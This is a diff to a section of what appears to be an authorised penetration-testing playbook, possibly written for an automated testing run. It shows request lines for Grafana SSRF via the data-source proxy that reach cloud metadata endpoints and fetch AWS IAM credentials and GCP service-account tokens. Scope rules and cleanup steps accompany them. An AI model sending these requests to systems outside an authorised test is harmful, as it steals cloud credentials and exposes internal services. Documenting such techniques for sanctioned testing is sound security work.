@@ -95,13 +95,13 @@ This is the core value. Chain each exposure into something that matters. Always 
 Grafana OSS ships a **no-op URL validator** and an **empty `data_source_proxy_whitelist`** (empty = allow all). The proxy resolves the proxied path against the **selected data source's configured base URL**, so to reach an arbitrary host you must first create a data source (never edit an existing one: dashboards and alerts use it) whose URL is the internal/metadata target — this needs data-source write permission (Editor/Admin, or any role granted `datasources:create`/`:write`). Reusing an ordinary Prometheus data-source id and appending a metadata path just hits Prometheus, not the metadata service — do not report that as SSRF. Once a data source points at the target, the proxy issues the request server-side and returns the **full response body**.
 ```
 # Step 1: only when the signed rules allow writes, create a data source of the run's own:
-POST /api/datasources  {"name":"x","type":"prometheus","access":"proxy",
+POST /api/datasources  {"name":"<run id>-1","type":"prometheus","access":"proxy",
                         "url":"http://169.254.169.254"}       # returns the new <id>
 # Step 2: relay through THAT data source's id (path appended to its base URL):
 GET /api/datasources/proxy/<id>/latest/meta-data/iam/security-credentials/<role>   # AWS IMDSv1
 # GCP: base url http://metadata.google.internal + header Metadata-Flavor: Google
 #      → /computeMetadata/v1/instance/service-accounts/default/token
-# Internal APIs, k8s API server, admin panels, other cloud services (one DS per host)
+# Internal APIs, k8s API server, admin panels, other cloud services (one DS per host, each under a new name; if a create fails, never edit another)
 # Step 3: remove it
 DELETE /api/datasources/<id>
 ```
